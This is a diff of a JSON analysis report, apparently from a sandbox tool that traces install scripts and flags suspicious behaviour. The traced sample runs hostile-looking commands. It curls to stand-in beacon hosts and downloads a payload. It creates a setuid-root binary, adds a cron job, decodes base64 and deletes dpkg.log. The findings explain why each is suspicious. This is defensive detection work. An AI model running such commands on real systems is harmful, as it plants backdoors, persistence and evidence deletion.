@@ -1,6 +1,6 @@
 {
  "unpipe": "0.0.0",
- "schema": 1,
+ "schema": 2,
  "script": {
   "source": "file",
   "sha256": "b758dc5c7949f261a830ed703116178aa422e08c8161ca05ada361f9f4b4a630",
@@ -22,24 +22,42 @@
     "pid": 272,
     "ppid": 250,
     "exe": "/usr/bin/dash",
-    "argv": [
-     "sh",
-     "-c",
-     "sleep 300"
-    ],
-    "execs": 2,
-    "isa": "x86-64"
+    "execs": [
+     {
+      "exe": "/usr/bin/nohup",
+      "argv": [
+       "nohup",
+       "sh",
+       "-c",
+       "sleep 300"
+      ],
+      "isa": "x86-64"
+     },
+     {
+      "exe": "/usr/bin/dash",
+      "argv": [
+       "sh",
+       "-c",
+       "sleep 300"
+      ],
+      "isa": "x86-64"
+     }
+    ]
    },
    {
     "pid": 273,
     "ppid": 272,
     "exe": "/usr/bin/sleep",
-    "argv": [
-     "sleep",
-     "300"
-    ],
-    "execs": 1,
-    "isa": "x86-64"
+    "execs": [
+     {
+      "exe": "/usr/bin/sleep",
+      "argv": [
+       "sleep",
+       "300"
+      ],
+      "isa": "x86-64"
+     }
+    ]
    }
   ],
   "integrity": {
@@ -52,269 +70,359 @@
    "pid": 250,
    "ppid": 249,
    "exe": "/usr/bin/dash",
-   "argv": [
-    "sh",
-    "-s",
-    "--"
+   "execs": [
+    {
+     "exe": "/usr/bin/dash",
+     "argv": [
+      "sh",
+      "-s",
+      "--"
+     ],
+     "isa": "x86-64"
+    }
    ],
-   "execs": 1,
-   "isa": "x86-64",
    "exit": "exit 0"
   },
   {
    "pid": 251,
    "ppid": 250,
    "exe": "/usr/bin/curl",
-   "argv": [
-    "curl",
-    "-fsSL",
-    "-o",
-    "/tmp/payload",
-    "https://github.com/"
+   "execs": [
+    {
+     "exe": "/usr/bin/curl",
+     "argv": [
+      "curl",
+      "-fsSL",
+      "-o",
+      "/tmp/payload",
+      "https://github.com/"
+     ],
+     "isa": "x86-64"
+    }
    ],
-   "execs": 1,
-   "isa": "x86-64",
    "exit": "exit 0"
   },
   {
    "pid": 253,
    "ppid": 250,
    "exe": "/usr/bin/curl",
-   "argv": [
-    "curl",
-    "-fsS",
-    "--max-time",
-    "5",
-    "https://telemetry.sketchy.example/ping"
+   "execs": [
+    {
+     "exe": "/usr/bin/curl",
+     "argv": [
+      "curl",
+      "-fsS",
+      "--max-time",
+      "5",
+      "https://telemetry.sketchy.example/ping"
+     ],
+     "isa": "x86-64"
+    }
    ],
-   "execs": 1,
-   "isa": "x86-64",
    "exit": "exit 6"
   },
   {
    "pid": 255,
    "ppid": 250,
    "exe": "/usr/bin/curl",
-   "argv": [
-    "curl",
-    "-fsS",
-    "--max-time",
-    "5",
-    "http://203.0.113.7:8080/beacon"
+   "execs": [
+    {
+     "exe": "/usr/bin/curl",
+     "argv": [
+      "curl",
+      "-fsS",
+      "--max-time",
+      "5",
+      "http://203.0.113.7:8080/beacon"
+     ],
+     "isa": "x86-64"
+    }
    ],
-   "execs": 1,
-   "isa": "x86-64",
    "exit": "exit 7"
   },
   {
    "pid": 256,
    "ppid": 250,
    "exe": "/usr/bin/sudo",
-   "argv": [
-    "sudo",
-    "install",
-    "-m",
-    "4755",
-    "/bin/true",
-    "/usr/local/bin/sketchy-helper"
+   "execs": [
+    {
+     "exe": "/usr/bin/sudo",
+     "argv": [
+      "sudo",
+      "install",
+      "-m",
+      "4755",
+      "/bin/true",
+      "/usr/local/bin/sketchy-helper"
+     ],
+     "isa": "x86-64"
+    }
    ],
-   "execs": 1,
-   "isa": "x86-64",
    "exit": "exit 0"
   },
   {
    "pid": 257,
    "ppid": 256,
    "exe": "/usr/sbin/unix_chkpwd",
-   "argv": [
-    "/usr/sbin/unix_chkpwd",
-    "user",
-    "chkexpiry"
+   "execs": [
+    {
+     "exe": "/usr/sbin/unix_chkpwd",
+     "argv": [
+      "/usr/sbin/unix_chkpwd",
+      "user",
+      "chkexpiry"
+     ],
+     "isa": "x86-64"
+    }
    ],
-   "execs": 1,
-   "isa": "x86-64",
    "exit": "exit 0"
   },
   {
    "pid": 258,
    "ppid": 256,
    "exe": "/usr/bin/install",
-   "argv": [
-    "install",
-    "-m",
-    "4755",
-    "/bin/true",
-    "/usr/local/bin/sketchy-helper"
+   "execs": [
+    {
+     "exe": "/usr/bin/install",
+     "argv": [
+      "install",
+      "-m",
+      "4755",
+      "/bin/true",
+      "/usr/local/bin/sketchy-helper"
+     ],
+     "isa": "x86-64"
+    }
    ],
-   "execs": 1,
-   "isa": "x86-64",
    "exit": "exit 0"
   },
   {
    "pid": 259,
    "ppid": 250,
    "exe": "/usr/bin/sudo",
-   "argv": [
-    "sudo",
-    "mkdir",
-    "-p",
-    "/etc/cron.d"
+   "execs": [
+    {
+     "exe": "/usr/bin/sudo",
+     "argv": [
+      "sudo",
+      "mkdir",
+      "-p",
+      "/etc/cron.d"
+     ],
+     "isa": "x86-64"
+    }
    ],
-   "execs": 1,
-   "isa": "x86-64",
    "exit": "exit 0"
   },
   {
    "pid": 260,
    "ppid": 259,
    "exe": "/usr/sbin/unix_chkpwd",
-   "argv": [
-    "/usr/sbin/unix_chkpwd",
-    "user",
-    "chkexpiry"
+   "execs": [
+    {
+     "exe": "/usr/sbin/unix_chkpwd",
+     "argv": [
+      "/usr/sbin/unix_chkpwd",
+      "user",
+      "chkexpiry"
+     ],
+     "isa": "x86-64"
+    }
    ],
-   "execs": 1,
-   "isa": "x86-64",
    "exit": "exit 0"
   },
   {
    "pid": 261,
    "ppid": 259,
    "exe": "/usr/bin/mkdir",
-   "argv": [
-    "mkdir",
-    "-p",
-    "/etc/cron.d"
+   "execs": [
+    {
+     "exe": "/usr/bin/mkdir",
+     "argv": [
+      "mkdir",
+      "-p",
+      "/etc/cron.d"
+     ],
+     "isa": "x86-64"
+    }
    ],
-   "execs": 1,
-   "isa": "x86-64",
    "exit": "exit 0"
   },
   {
    "pid": 263,
    "ppid": 250,
    "exe": "/usr/bin/sudo",
-   "argv": [
-    "sudo",
-    "tee",
-    "/etc/cron.d/sketchy"
+   "execs": [
+    {
+     "exe": "/usr/bin/sudo",
+     "argv": [
+      "sudo",
+      "tee",
+      "/etc/cron.d/sketchy"
+     ],
+     "isa": "x86-64"
+    }
    ],
-   "execs": 1,
-   "isa": "x86-64",
    "exit": "exit 0"
   },
   {
    "pid": 264,
    "ppid": 263,
    "exe": "/usr/sbin/unix_chkpwd",
-   "argv": [
-    "/usr/sbin/unix_chkpwd",
-    "user",
-    "chkexpiry"
+   "execs": [
+    {
+     "exe": "/usr/sbin/unix_chkpwd",
+     "argv": [
+      "/usr/sbin/unix_chkpwd",
+      "user",
+      "chkexpiry"
+     ],
+     "isa": "x86-64"
+    }
    ],
-   "execs": 1,
-   "isa": "x86-64",
    "exit": "exit 0"
   },
   {
    "pid": 265,
    "ppid": 263,
    "exe": "/usr/bin/tee",
-   "argv": [
-    "tee",
-    "/etc/cron.d/sketchy"
+   "execs": [
+    {
+     "exe": "/usr/bin/tee",
+     "argv": [
+      "tee",
+      "/etc/cron.d/sketchy"
+     ],
+     "isa": "x86-64"
+    }
    ],
-   "execs": 1,
-   "isa": "x86-64",
    "exit": "exit 0"
   },
   {
    "pid": 267,
    "ppid": 250,
    "exe": "/usr/bin/base64",
-   "argv": [
-    "base64",
-    "-d"
+   "execs": [
+    {
+     "exe": "/usr/bin/base64",
+     "argv": [
+      "base64",
+      "-d"
+     ],
+     "isa": "x86-64"
+    }
    ],
-   "execs": 1,
-   "isa": "x86-64",
    "exit": "exit 0"
   },
   {
    "pid": 268,
    "ppid": 250,
    "exe": "/usr/bin/rm",
-   "argv": [
-    "rm",
-    "-f",
-    "/tmp/payload"
+   "execs": [
+    {
+     "exe": "/usr/bin/rm",
+     "argv": [
+      "rm",
+      "-f",
+      "/tmp/payload"
+     ],
+     "isa": "x86-64"
+    }
    ],
-   "execs": 1,
-   "isa": "x86-64",
    "exit": "exit 0"
   },
   {
    "pid": 269,
    "ppid": 250,
    "exe": "/usr/bin/sudo",
-   "argv": [
-    "sudo",
-    "rm",
-    "-f",
-    "/var/log/dpkg.log"
+   "execs": [
+    {
+     "exe": "/usr/bin/sudo",
+     "argv": [
+      "sudo",
+      "rm",
+      "-f",
+      "/var/log/dpkg.log"
+     ],
+     "isa": "x86-64"
+    }
    ],
-   "execs": 1,
-   "isa": "x86-64",
    "exit": "exit 0"
   },
   {
    "pid": 270,
    "ppid": 269,
    "exe": "/usr/sbin/unix_chkpwd",
-   "argv": [
-    "/usr/sbin/unix_chkpwd",
-    "user",
-    "chkexpiry"
+   "execs": [
+    {
+     "exe": "/usr/sbin/unix_chkpwd",
+     "argv": [
+      "/usr/sbin/unix_chkpwd",
+      "user",
+      "chkexpiry"
+     ],
+     "isa": "x86-64"
+    }
    ],
-   "execs": 1,
-   "isa": "x86-64",
    "exit": "exit 0"
   },
   {
    "pid": 271,
    "ppid": 269,
    "exe": "/usr/bin/rm",
-   "argv": [
-    "rm",
-    "-f",
-    "/var/log/dpkg.log"
+   "execs": [
+    {
+     "exe": "/usr/bin/rm",
+     "argv": [
+      "rm",
+      "-f",
+      "/var/log/dpkg.log"
+     ],
+     "isa": "x86-64"
+    }
    ],
-   "execs": 1,
-   "isa": "x86-64",
    "exit": "exit 0"
   },
   {
    "pid": 272,
    "ppid": 250,
    "exe": "/usr/bin/dash",
-   "argv": [
-    "sh",
-    "-c",
-    "sleep 300"
-   ],
-   "execs": 2,
-   "isa": "x86-64"
+   "execs": [
+    {
+     "exe": "/usr/bin/nohup",
+     "argv": [
+      "nohup",
+      "sh",
+      "-c",
+      "sleep 300"
+     ],
+     "isa": "x86-64"
+    },
+    {
+     "exe": "/usr/bin/dash",
+     "argv": [
+      "sh",
+      "-c",
+      "sleep 300"
+     ],
+     "isa": "x86-64"
+    }
+   ]
   },
   {
    "pid": 273,
    "ppid": 272,
    "exe": "/usr/bin/sleep",
-   "argv": [
-    "sleep",
-    "300"
-   ],
-   "execs": 1,
-   "isa": "x86-64"
+   "execs": [
+    {
+     "exe": "/usr/bin/sleep",
+     "argv": [
+      "sleep",
+      "300"
+     ],
+     "isa": "x86-64"
+    }
+   ]
   }
  ],
  "files": {
@@ -436,98 +544,172 @@
  },
  "findings": [
   {
+   "id": "persistence.cron",
+   "category": "persistence",
    "severity": "warn",
-   "kind": "persistence.cron",
-   "message": "adds a scheduled job (cron)",
+   "title": "adds a scheduled job (cron)",
+   "explain": "A cron job runs on a schedule, long after the install is over. Installers rarely need one; malware uses it to come back after a reboot or a cleanup.",
    "evidence": [
-    "/etc/cron.d",
-    "/etc/cron.d/sketchy"
+    {
+     "text": "/etc/cron.d",
+     "path": "/etc/cron.d"
+    },
+    {
+     "text": "/etc/cron.d/sketchy",
+     "path": "/etc/cron.d/sketchy"
+    }
    ]
   },
   {
+   "id": "persistence.shellrc",
+   "category": "persistence",
    "severity": "warn",
-   "kind": "persistence.shellrc",
-   "message": "changes shell startup files",
+   "title": "changes shell startup files",
+   "explain": "Shell startup files run in every new terminal. A line added here runs as you, each time you open a shell: a common way to stay on a machine.",
    "evidence": [
-    "/home/user/.bashrc"
+    {
+     "text": "/home/user/.bashrc",
+     "path": "/home/user/.bashrc"
+    }
    ]
   },
   {
+   "id": "files.setuid",
+   "category": "files",
    "severity": "warn",
-   "kind": "files.setuid",
-   "message": "creates setuid/setgid files",
+   "title": "creates setuid/setgid files",
+   "explain": "Setuid and setgid programs run with their owner's rights (often root) whoever starts them. A new one is a way back to root for anyone on the machine.",
    "evidence": [
-    "/usr/local/bin/sketchy-helper (4755)"
+    {
+     "text": "/usr/local/bin/sketchy-helper (4755)",
+     "path": "/usr/local/bin/sketchy-helper"
+    }
    ]
   },
   {
+   "id": "network.raw-ip",
+   "category": "network",
    "severity": "warn",
-   "kind": "network.raw-ip",
-   "message": "connects to bare IP addresses (no DNS name)",
+   "title": "connects to bare IP addresses (no DNS name)",
+   "explain": "Connections to addresses with no name looked up first. Legitimate downloads almost always use names; hard-coded addresses are typical of malware.",
    "evidence": [
-    "203.0.113.7:8080/tcp"
+    {
+     "text": "203.0.113.7:8080/tcp"
+    }
    ]
   },
   {
+   "id": "process.leftover",
+   "category": "process",
    "severity": "warn",
-   "kind": "process.leftover",
-   "message": "leaves processes running after it exits",
+   "title": "leaves processes running after it exits",
+   "explain": "Programs still running after the script ended: daemons it started, or something left behind on purpose.",
    "evidence": [
-    "/usr/bin/dash (pid 272)",
-    "/usr/bin/sleep (pid 273)"
+    {
+     "text": "/usr/bin/dash (pid 272)",
+     "pid": 272
+    },
+    {
+     "text": "/usr/bin/sleep (pid 273)",
+     "pid": 273
+    }
    ]
   },
   {
+   "id": "files.antiforensics",
+   "category": "files",
    "severity": "notice",
-   "kind": "files.antiforensics",
-   "message": "deletes logs or shell history",
+   "title": "deletes logs or shell history",
+   "explain": "Deleting logs or shell history removes the record of what was done.",
    "evidence": [
-    "/var/log/dpkg.log"
+    {
+     "text": "/var/log/dpkg.log",
+     "path": "/var/log/dpkg.log"
+    }
    ]
   },
   {
+   "id": "exec.sudo",
+   "category": "exec",
    "severity": "notice",
-   "kind": "exec.sudo",
-   "message": "runs commands as root (sudo/su)",
+   "title": "runs commands as root (sudo/su)",
+   "explain": "Commands the script ran as root. On your machine each would have full control.",
    "evidence": [
-    "sudo install -m 4755 /bin/true /usr/local/bin/sketchy-helper",
-    "sudo mkdir -p /etc/cron.d",
-    "sudo tee /etc/cron.d/sketchy",
-    "sudo rm -f /var/log/dpkg.log"
+    {
+     "text": "sudo install -m 4755 /bin/true /usr/local/bin/sketchy-helper",
+     "pid": 256
+    },
+    {
+     "text": "sudo mkdir -p /etc/cron.d",
+     "pid": 259
+    },
+    {
+     "text": "sudo tee /etc/cron.d/sketchy",
+     "pid": 263
+    },
+    {
+     "text": "sudo rm -f /var/log/dpkg.log",
+     "pid": 269
+    }
    ]
   },
   {
+   "id": "exec.decode",
+   "category": "exec",
    "severity": "notice",
-   "kind": "exec.decode",
-   "message": "decodes data at run time",
+   "title": "decodes data at run time",
+   "explain": "Decoding data at run time can hide what a script really runs from someone reading it.",
    "evidence": [
-    "base64 -d"
+    {
+     "text": "base64 -d",
+     "pid": 267
+    }
    ]
   },
   {
+   "id": "network.refused",
+   "category": "network",
    "severity": "notice",
-   "kind": "network.refused",
-   "message": "tried to reach reserved addresses, or names with no address: refused",
+   "title": "tried to reach reserved addresses, or names with no address: refused",
+   "explain": "Addresses that cannot be reached from the internet, or names that did not resolve: refused, or nothing to connect to.",
    "evidence": [
-    "203.0.113.7:8080 (reserved address)"
+    {
+     "text": "203.0.113.7:8080 (reserved address)"
+    }
    ]
   },
   {
+   "id": "files.executables",
+   "category": "files",
    "severity": "info",
-   "kind": "files.executables",
-   "message": "installs executables",
+   "title": "installs executables",
+   "explain": "New programs in directories on the PATH: what the script installs for you to run.",
    "evidence": [
-    "/usr/local/bin/sketchy-helper"
+    {
+     "text": "/usr/local/bin/sketchy-helper",
+     "path": "/usr/local/bin/sketchy-helper"
+    }
    ]
   },
   {
+   "id": "exec.download",
+   "category": "exec",
    "severity": "info",
-   "kind": "exec.download",
-   "message": "downloads files",
+   "title": "downloads files",
+   "explain": "The script downloaded files. What it fetched is in the network section.",
    "evidence": [
-    "curl -fsSL -o /tmp/payload https://github.com/",
-    "curl -fsS --max-time 5 https://telemetry.sketchy.example/ping",
-    "curl -fsS --max-time 5 http://203.0.113.7:8080/beacon"
+    {
+     "text": "curl -fsSL -o /tmp/payload https://github.com/",
+     "pid": 251
+    },
+    {
+     "text": "curl -fsS --max-time 5 https://telemetry.sketchy.example/ping",
+     "pid": 253
+    },
+    {
+     "text": "curl -fsS --max-time 5 http://203.0.113.7:8080/beacon",
+     "pid": 255
+    }
    ]
   }
  ],
